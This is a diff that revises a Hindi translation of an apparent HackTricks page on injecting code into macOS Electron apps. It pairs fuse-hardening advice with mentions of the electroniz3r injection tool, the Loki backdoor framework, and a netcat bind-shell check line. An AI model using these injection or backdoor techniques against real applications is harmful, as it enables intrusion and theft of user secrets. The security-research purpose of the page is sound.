-* यदि आपके application को वैध रूप से helper Node.js process की जरूरत है, तो उन fuses को फिर से enable करने के बजाय नए **UtilityProcess** API का उपयोग करें। 
+* प्रोडक्शन बिल्ड में `RunAsNode` और `EnableNodeCliInspectArguments` फ़्यूज़ अक्षम करें।
+* यदि आपके एप्लिकेशन को वैध रूप से सहायक Node.js प्रक्रिया की आवश्यकता है, तो उन फ़्यूज़ को फिर से सक्षम करने के बजाय नए **UtilityProcess** API का उपयोग करें। 
 
-## Automatic Injection
+## <span class="translation-source-anchor" id="automatic-injection"></span>स्वचालित इंजेक्शन
 
 - [**electroniz3r**](https://github.com/r3ggi/electroniz3r)
 
-Tool [**electroniz3r**](https://github.com/r3ggi/electroniz3r) का उपयोग installed **vulnerable electron applications को खोजने** और उनमें code inject करने के लिए आसानी से किया जा सकता है। यह tool **`--inspect`** technique इस्तेमाल करने की कोशिश करेगा:<sup>[[5]](#references)</sup>
+इंस्टॉल किए गए असुरक्षित Electron एप्लिकेशन **खोजने और उनमें कोड इंजेक्ट करने** के लिए [**electroniz3r**](https://github.com/r3ggi/electroniz3r) टूल का आसानी से उपयोग किया जा सकता है। यह टूल **`--inspect`** तकनीक का उपयोग करने की कोशिश करेगा:<sup>[[5]](#references)</sup>
 
-आपको इसे खुद compile करना होगा और इसका उपयोग इस तरह कर सकते हैं:
+आपको इसे स्वयं कंपाइल करना होगा और इसका उपयोग इस तरह कर सकते हैं:
 
 ```bash
 # Find electron apps
@@ -496,19 +496,19 @@ Shell binding requested. Check `nc 127.0.0.1 12345`
 
 - [https://github.com/boku7/Loki](https://github.com/boku7/Loki)
 
-Loki को Electron applications में backdoor डालने के लिए बनाया गया था। यह applications की JavaScript files को Loki Command & Control JavaScript files से बदलता है।
+Loki को Electron एप्लिकेशन में बैकडोर डालने के लिए डिज़ाइन किया गया था। यह एप्लिकेशन की JavaScript फ़ाइलों को Loki की Command & Control JavaScript फ़ाइलों से बदलकर ऐसा करता है।
 
 ## <span class="translation-source-anchor" id="references"></span>संदर्भ
 
-- [1] [Electron Fuses](https://www.electronjs.org/docs/latest/tutorial/fuses)
-- [2] [Third-Party Frameworks के जरिए macOS Injection - TrustedSec](https://www.trustedsec.com/blog/macos-injection-via-third-party-frameworks)
-- [3] [Filetype confusion के जरिए ASAR Integrity bypass (GHSA-7m48-wc93-9g85)](https://github.com/electron/electron/security/advisories/GHSA-7m48-wc93-9g85)
-- [4] ['runAsNode' CVEs के बारे में बयान - Electron](https://www.electronjs.org/blog/statement-run-as-node-cves)
-- [5] [DEF CON 31 - ELECTRONizing macOS Privacy - आपकी Red Teaming Armory में एक नया हथियार - Wojciech Reguła](https://m.youtube.com/watch?v=VWQY5R2A6X8)
-- [6] [Environment Variables | Electron](https://www.electronjs.org/docs/latest/api/environment-variables#electron_run_as_node)
-- [7] [Electron apps आपके secrets को गोपनीय रूप से क्यों store नहीं कर सकते: --inspect option](https://medium.com/@metnew/why-electron-apps-cant-store-your-secrets-confidentially-inspect-option-a49950d6d51f)
-- [8] [HackerOne Report #1274695 - Electron debugging का दुरुपयोग करके मनमानी files download करना](https://hackerone.com/reports/1274695)
-- [9] [Cookie Jar में हाथ: Chromium के Remote Debugger Port से Cookies Dump करना - SpecterOps](https://posts.specterops.io/hands-in-the-cookie-jar-dumping-cookies-with-chromiums-remote-debugger-port-34c4f468844e)
-- [10] [Chromium के Remote Debugger से Cookie Dumping की विफलताओं को Debug करना - slyd0g](https://slyd0g.medium.com/debugging-cookie-dumping-failures-with-chromiums-remote-debugger-8a4c4d19429f)
+- [1] [इलेक्ट्रॉन फ़्यूज़](https://www.electronjs.org/docs/latest/tutorial/fuses)
+- [2] [तृतीय-पक्ष फ़्रेमवर्क के ज़रिए macOS में इंजेक्शन - TrustedSec](https://www.trustedsec.com/blog/macos-injection-via-third-party-frameworks)
+- [3] [फ़ाइल प्रकार की गड़बड़ी के ज़रिए ASAR इंटीग्रिटी को बायपास करना (GHSA-7m48-wc93-9g85)](https://github.com/electron/electron/security/advisories/GHSA-7m48-wc93-9g85)
+- [4] ['runAsNode' CVE के बारे में वक्तव्य - Electron](https://www.electronjs.org/blog/statement-run-as-node-cves)
+- [5] [DEF CON 31 - macOS गोपनीयता को ELECTRON बनाना - आपकी रेड टीमिंग शस्त्रागार का एक नया हथियार - Wojciech Reguła](https://m.youtube.com/watch?v=VWQY5R2A6X8)
+- [6] [पर्यावरण चर | Electron](https://www.electronjs.org/docs/latest/api/environment-variables#electron_run_as_node)
+- [7] [Electron ऐप्स आपके रहस्यों को गोपनीय रूप से क्यों संग्रहीत नहीं कर सकते: --inspect विकल्प](https://medium.com/@metnew/why-electron-apps-cant-store-your-secrets-confidentially-inspect-option-a49950d6d51f)
+- [8] [HackerOne रिपोर्ट #1274695 - Electron डिबगिंग का दुरुपयोग करके मनमानी फ़ाइलें डाउनलोड की गईं](https://hackerone.com/reports/1274695)
+- [9] [कुकी जार में हाथ: Chromium के रिमोट डिबगर पोर्ट से कुकीज़ डंप करना - SpecterOps](https://posts.specterops.io/hands-in-the-cookie-jar-dumping-cookies-with-chromiums-remote-debugger-port-34c4f468844e)
+- [10] [Chromium के रिमोट डिबगर से कुकी डंपिंग विफलताओं को डीबग करना - slyd0g](https://slyd0g.medium.com/debugging-cookie-dumping-failures-with-chromiums-remote-debugger-8a4c4d19429f)
 
 {{#include ../../../banners/hacktricks-training.md}}
